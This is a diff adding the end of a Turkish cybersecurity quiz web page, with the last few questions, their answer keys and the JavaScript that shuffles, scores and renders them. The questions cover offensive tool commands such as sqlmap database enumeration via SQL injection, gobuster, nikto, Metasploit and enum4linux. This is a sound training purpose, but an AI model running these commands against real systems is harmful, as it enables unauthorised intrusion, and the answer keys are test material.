+      { id: 246, question: "Bir web sitesinde SQL Enjeksiyonu açığı bulmak ve veritabanlarını listelemek için sqlmap ile hangi komut kullanılır?", options: ["sqlmap -u \"http://hedef.local/urun.php?id=1\" --dbs", "sqlmap -t http://hedef.local --scan-ports", "sqlmap -i http://hedef.local --dump-ram", "sqlmap -w wordlist.txt http://hedef.local", "sqlmap -sS -p 3306 http://hedef.local"], correctIndex: 0, explanation: "sqlmap'te -u hedef URL'yi, --dbs ise mevcut veritabanlarını listelemeyi belirtir." },
+      { id: 247, question: "gobuster dir -u http://10.10.10.5 -w common.txt -x php,html komutu ne işe yarar?", options: ["Hedef sunucunun SSH parolasını kırar.", "Web sitesindeki gizli klasörleri ile .php ve .html dosyalarını tarar.", "Hedef sistemin DNS kayıtlarını siler.", "Kablosuz ağ şifrelerini yakalar.", "Web sunucusunun SSL sertifikasını yeniler."], correctIndex: 1, explanation: "dir modu dizin taraması yapar, -x ise belirtilen uzantılara sahip dosyaları arar." },
+      { id: 248, question: "Metasploit (msfconsole) içinde bir zafiyet modülünü aramak ve seçmek için sırasıyla hangi komutlar kullanılır?", options: ["find ve run", "search ve use", "grep ve load", "scan ve exec", "list ve start"], correctIndex: 1, explanation: "msfconsole'da modül aramak için search, seçmek için use komutu kullanılır." },
+      { id: 249, question: "Kali Linux'ta nikto -h http://192.168.1.30 komutu ne amaçla kullanılır?", options: ["Kablosuz ağ (Wi-Fi) parolasını kırmak", "Hedef web sunucusundaki bilinen güvenlik açıklarını ve eski yazılımları taramak", "Yerel ağda ARP zehirlemesi yapmak", "Veritabanı tablolarını indirmek", "İşletim sistemi çekirdeğini güncellemek"], correctIndex: 1, explanation: "Nikto, web sunucularındaki bilinen açıkları ve yapılandırma hatalarını tarar." },
+      { id: 250, question: "Windows veya Samba (SMB) sunucularından kullanıcı adları ve paylaşılan klasör bilgilerini toplamak için hangi komut kullanılır?", options: ["enum4linux -a 192.168.1.40", "airmon-ng start 192.168.1.40", "sqlmap -smb 192.168.1.40", "msfvenom -enum 192.168.1.40", "john --smb 192.168.1.40"], correctIndex: 0, explanation: "enum4linux -a, Windows/Samba sistemlerinden kullanıcı, grup ve paylaşım bilgilerini toplar." }
+    ];
+
+    const LETTERS = ['A', 'B', 'C', 'D', 'E'];
+
+    const state = {
+      deck: [],
+      currentIdx: 0,
+      viewMode: 'single',
+      paletteOpen: false,
+      retrySubset: false,
+      showSummary: false
+    };
+
+    function shuffle(arr) {
+      const a = arr.slice();
+      for (let i = a.length - 1; i > 0; i--) {
+        const j = Math.floor(Math.random() * (i + 1));
+        const tmp = a[i];
+        a[i] = a[j];
+        a[j] = tmp;
+      }
+      return a;
+    }
+
+    function buildDeck(sourceQuestions) {
+      return shuffle(sourceQuestions).map((q) => {
+        const wrappedOptions = q.options.map((text, idx) => ({
+          text,
+          isCorrect: idx === q.correctIndex
+        }));
+        return {
+          id: q.id,
+          question: q.question,
+          options: shuffle(wrappedOptions),
+          explanation: q.explanation,
+          selectedIdx: null
+        };
+      });
+    }
+
+    function showToast(msg) {
+      const el = document.getElementById('toast');
+      el.textContent = msg;
+      el.classList.add('show');
+      clearTimeout(showToast._t);
+      showToast._t = setTimeout(() => el.classList.remove('show'), 2200);
+    }
+
+    function getCounts() {
+      let correct = 0;
+      let wrong = 0;
+      for (const q of state.deck) {
+        if (q.selectedIdx === null) continue;
+        if (q.options[q.selectedIdx].isCorrect) correct++;
+        else wrong++;
+      }
+      const total = state.deck.length;
+      const answered = correct + wrong;
+      return { correct, wrong, answered, left: total - answered, total };
+    }
+
+    function updateHeader() {
+      const { correct, wrong, answered, left, total } = getCounts();
+      document.getElementById('statCorrect').textContent = `Doğru: ${correct}`;
+      document.getElementById('statWrong').textContent = `Yanlış: ${wrong}`;
+      document.getElementById('statLeft').textContent = `Kalan: ${left}`;
+
+      const pct = total > 0 ? Math.round((answered / total) * 100) : 0;
+      document.getElementById('progressFill').style.width = `${pct}%`;
+      document.getElementById('progressText').textContent = `${answered} / ${total}`;
+
+      const retryBtn = document.getElementById('btnRetryWrong');
+      retryBtn.style.display = wrong > 0 ? 'inline-flex' : 'none';
+      if (wrong > 0) retryBtn.textContent = `Yanlışları Çöz (${wrong})`;
+
+      const sub = document.getElementById('modeSubtitle');
+      sub.textContent = state.retrySubset
+        ? `Yanlış tekrarı: ${total} soru • Sorular ve şıklar karışık`
+        : `${total} soru • Her yeniden çözümde sorular ve şıklar karışır`;
+
+      document.getElementById('btnModeSingle').classList.toggle('active', state.viewMode === 'single');
+      document.getElementById('btnModeList').classList.toggle('active', state.viewMode === 'list');
+    }
+
+    function escapeHtml(str) {
+      return String(str)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;');
+    }
+
+    function renderQuestionCard(q, index) {
+      const answered = q.selectedIdx !== null;
+      const isUserCorrect = answered && q.options[q.selectedIdx].isCorrect;
+      const correctIdx = q.options.findIndex((o) => o.isCorrect);
+      const correctLetter = LETTERS[correctIdx];
+
+      const optionsHtml = q.options.map((opt, optIdx) => {
+        const letter = LETTERS[optIdx];
+        let cls = 'option-btn';
+        let tag = '';
+
+        if (answered) {
+          if (opt.isCorrect) {
+            cls += ' is-correct';
+            tag = `<span class="opt-tag">✓ Doğru Cevap</span>`;
+          } else if (optIdx === q.selectedIdx) {
+            cls += ' is-wrong';
+            tag = `<span class="opt-tag">✕ Seçiminiz</span>`;
+          } else {
+            cls += ' is-dimmed';
+          }
+        }
+
+        return `
+          <button
+            type="button"
+            class="${cls}"
+            data-qidx="${index}"
+            data-oidx="${optIdx}"
+            ${answered ? 'disabled' : ''}
+          >
+            <span class="opt-letter">${letter}</span>
+            <span class="opt-label">${escapeHtml(opt.text)}</span>
+            ${tag}
+          </button>
+        `;
+      }).join('');
+
+      let feedbackHtml = '';
+      if (answered) {
+        feedbackHtml = `
+          <div class="feedback-box ${isUserCorrect ? 'correct' : 'wrong'}">
+            <div class="feedback-head">
+              ${isUserCorrect ? '✓ Tebrikler, doğru cevap!' : '✕ Yanlış cevap.'}
+            </div>
+            ${!isUserCorrect ? `<div class="feedback-correct-answer">Doğru cevap: ${correctLetter}) ${escapeHtml(q.options[correctIdx].text)}</div>` : ''}
+            <div>${escapeHtml(q.explanation)}</div>
+          </div>
+        `;
+      }
+
+      return `
+        <article class="question-card" id="card-${index}">
+          <div class="q-meta">
+            <span class="q-badge">Soru ${index + 1} / ${state.deck.length}</span>
+            <span class="q-orig">Belge no: #${q.id}</span>
+          </div>
+          <div class="q-text">${escapeHtml(q.question)}</div>
+          <div class="options-list">
+            ${optionsHtml}
+          </div>
+          ${feedbackHtml}
+        </article>
+      `;
+    }
+
+    function renderSummaryCard() {
+      const { correct, wrong, total } = getCounts();
+      const pct = total > 0 ? Math.round((correct / total) * 100) : 0;
+      const msg =
+        pct >= 90 ? 'Harika sonuç! Konulara çok hâkimsin.' :
+        pct >= 75 ? 'Çok iyi gidiyorsun, birkaç tekrar daha tamamdır.' :
+        pct >= 50 ? 'İyi bir temel var; yanlışları tekrar çözmek hızlı katkı sağlar.' :
+        'Başlangıç için güzel pratik. Yanlışlara odaklanıp tekrar deneyebilirsin.';
+
+      return `
+        <section class="summary-card">
+          <div class="summary-title">Test Tamamlandı</div>
+          <div class="summary-score">%${pct}</div>
+          <div class="summary-sub">${msg}</div>
+          <div class="summary-grid">
+            <div class="summary-box c"><div class="num">${correct}</div><div class="lbl">Doğru</div></div>
+            <div class="summary-box w"><div class="num">${wrong}</div><div class="lbl">Yanlış</div></div>
+            <div class="summary-box"><div class="num">${total}</div><div class="lbl">Toplam</div></div>
+          </div>
+          <div class="summary-actions">
+            ${wrong > 0 ? `<button type="button" class="btn btn-primary" id="btnSummaryRetryWrong">Yanlışları Karıştır &amp; Çöz (${wrong})</button>` : ''}
+            <button type="button" class="btn ${wrong === 0 ? 'btn-primary' : ''}" id="btnSummaryRestartAll">Tüm Testi Karıştır &amp; Çöz</button>
+            <button type="button" class="btn" id="btnSummaryReview">Sorulara Göz At</button>
+          </div>
+        </section>
+      `;
+    }
+
+    function renderPalette() {
+      const dots = state.deck.map((q, i) => {
+        let cls = 'p-dot';
+        if (i === state.currentIdx && state.viewMode === 'single') cls += ' current';
+        if (q.selectedIdx !== null) {
+          cls += q.options[q.selectedIdx].isCorrect ? ' correct' : ' wrong';
+        }
+        return `<button type="button" class="${cls}" data-jump="${i}">${i + 1}</button>`;
+      }).join('');
+
+      return `
+        <div class="palette-toggle-row">
+          <button type="button" class="btn" id="btnTogglePalette">
+            ${state.paletteOpen ? 'Soru Haritasını Gizle' : 'Soru Haritasını Göster'} (${state.deck.length})
+          </button>
+          <span class="hint-text">Kısayol: A–E veya 1–5 seç • ← → geçiş</span>
+        </div>
+        <div class="palette-panel ${state.paletteOpen ? '' : 'hidden'}" id="palettePanel">
+          <div class="palette-grid">${dots}</div>
+        </div>
+      `;
+    }
+
+    function render() {
+      updateHeader();
+      const container = document.getElementById('mainContainer');
+
+      if (state.showSummary) {
+        container.innerHTML = renderSummaryCard();
+        const rw = document.getElementById('btnSummaryRetryWrong');
+        if (rw) rw.addEventListener('click', retryWrongQuestions);
+        document.getElementById('btnSummaryRestartAll').addEventListener('click', restartAll);
+        document.getElementById('btnSummaryReview').addEventListener('click', () => {
+          state.showSummary = false;
+          state.viewMode = 'list';
+          render();
+        });
+        return;
+      }
+
+      if (state.viewMode === 'single') {
+        const q = state.deck[state.currentIdx];
+        const { left } = getCounts();
+        const isFirst = state.currentIdx === 0;
+        const isLast = state.currentIdx === state.deck.length - 1;
+
+        container.innerHTML = `
+          ${renderPalette()}
+          ${renderQuestionCard(q, state.currentIdx)}
+          <div class="nav-row">
+            <button type="button" class="btn" id="btnPrev" ${isFirst ? 'disabled' : ''}>← Önceki</button>
+            ${left === 0
+              ? `<button type="button" class="btn btn-primary" id="btnFinish">Sonucu Gör</button>`
+              : `<button type="button" class="btn btn-primary" id="btnNext" ${isLast ? 'disabled' : ''}>Sonraki →</button>`
+            }
+          </div>
+        `;
+
+        document.getElementById('btnTogglePalette').addEventListener('click', () => {
+          state.paletteOpen = !state.paletteOpen;
+          render();
+        });
+
+        const prev = document.getElementById('btnPrev');
+        if (prev) prev.addEventListener('click', () => {
+          if (state.currentIdx > 0) { state.currentIdx--; render(); }
+        });
+
+        const next = document.getElementById('btnNext');
+        if (next) next.addEventListener('click', () => {
+          if (state.currentIdx < state.deck.length - 1) { state.currentIdx++; render(); }
+        });
+
+        const fin = document.getElementById('btnFinish');
+        if (fin) fin.addEventListener('click', () => {
+          state.showSummary = true;
+          window.scrollTo({ top: 0, behavior: 'smooth' });
+          render();
+        });
+      } else {
+        const { left } = getCounts();
+        const listHtml = state.deck.map((q, i) => renderQuestionCard(q, i)).join('');
+        container.innerHTML = `${left === 0 ? renderSummaryCard() : ''}${listHtml}`;
+        if (left === 0) {
+          const rw = document.getElementById('btnSummaryRetryWrong');
+          if (rw) rw.addEventListener('click', retryWrongQuestions);
+          const ra = document.getElementById('btnSummaryRestartAll');
+          if (ra) ra.addEventListener('click', restartAll);
+          const rev = document.getElementById('btnSummaryReview');
+          if (rev) rev.style.display = 'none';
+        }
+      }
+    }
+
+    function selectOption(qIdx, oIdx) {
+      const q = state.deck[qIdx];
+      if (!q || q.selectedIdx !== null) return;
+      if (oIdx < 0 || oIdx >= q.options.length) return;
+      q.selectedIdx = oIdx;
+
+      if (state.viewMode === 'list') {
+        const oldCard = document.getElementById(`card-${qIdx}`);
+        if (oldCard) {
+          const wrapper = document.createElement('div');
+          wrapper.innerHTML = renderQuestionCard(q, qIdx);
+          oldCard.replaceWith(wrapper.firstElementChild);
+        }
+        updateHeader();
+        if (getCounts().left === 0) render();
+      } else {
+        render();
+      }
+    }
+
+    function restartAll() {
+      state.retrySubset = false;
+      state.showSummary = false;
+      state.deck = buildDeck(RAW_QUESTIONS);
+      state.currentIdx = 0;
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+      render();
+      showToast('Sorular ve şıklar yeniden karıştırıldı!');
+    }
+
+    function retryWrongQuestions() {
+      const wrongIds = new Set(
+        state.deck
+          .filter((q) => q.selectedIdx !== null && !q.options[q.selectedIdx].isCorrect)
+          .map((q) => q.id)
+      );
+      if (wrongIds.size === 0) return;
+      const subset = RAW_QUESTIONS.filter((q) => wrongIds.has(q.id));
+      state.retrySubset = true;
+      state.showSummary = false;
+      state.deck = buildDeck(subset);
+      state.currentIdx = 0;
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+      render();
+      showToast(`${subset.length} yanlış soru karıştırıldı.`);
+    }
+
+    function applyTheme(dark) {
+      document.body.classList.toggle('dark', dark);
+      document.getElementById('iconSun').style.display = dark ? 'block' : 'none';
+      document.getElementById('iconMoon').style.display = dark ? 'none' : 'block';
+      try { localStorage.setItem('sibersavunma_quiz_theme', dark ? 'dark' : 'light'); } catch (e) {}
+    }
+
+    document.getElementById('mainContainer').addEventListener('click', (e) => {
+      const optBtn = e.target.closest('.option-btn');
+      if (optBtn && !optBtn.disabled) {
+        selectOption(Number(optBtn.dataset.qidx), Number(optBtn.dataset.oidx));
+        return;
+      }
+
+      const jumpBtn = e.target.closest('[data-jump]');
+      if (jumpBtn) {
+        state.currentIdx = Number(jumpBtn.dataset.jump);
+        state.viewMode = 'single';
+        render();
+      }
+    });
+
+    document.getElementById('btnRestart').addEventListener('click', restartAll);
+    document.getElementById('btnRetryWrong').addEventListener('click', retryWrongQuestions);
+
+    document.getElementById('btnModeSingle').addEventListener('click', () => {
+      state.showSummary = false;
+      state.viewMode = 'single';
+      render();
+    });
+
+    document.getElementById('btnModeList').addEventListener('click', () => {
+      state.showSummary = false;
+      state.viewMode = 'list';
+      render();
+    });
+
+    document.getElementById('btnTheme').addEventListener('click', () => {
+      applyTheme(!document.body.classList.contains('dark'));
+    });
+
+    document.addEventListener('keydown', (e) => {
+      if (state.viewMode !== 'single' || state.showSummary) return;
+      if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') return;
+
+      const key = e.key.toLowerCase();
+      if (key === 'arrowright') {
+        if (state.currentIdx < state.deck.length - 1) { state.currentIdx++; render(); }
+      } else if (key === 'arrowleft') {
+        if (state.currentIdx > 0) { state.currentIdx--; render(); }
+      } else if (['1', '2', '3', '4', '5'].includes(key)) {
+        selectOption(state.currentIdx, Number(key) - 1);
+      } else if (['a', 'b', 'c', 'd', 'e'].includes(key)) {
+        selectOption(state.currentIdx, key.charCodeAt(0) - 97);
+      }
+    });
+
+    try {
+      if (localStorage.getItem('sibersavunma_quiz_theme') === 'dark') applyTheme(true);
+    } catch (e) {}
+
+    state.deck = buildDeck(RAW_QUESTIONS);
+    render();
+  </script>
+</body>
+</html>
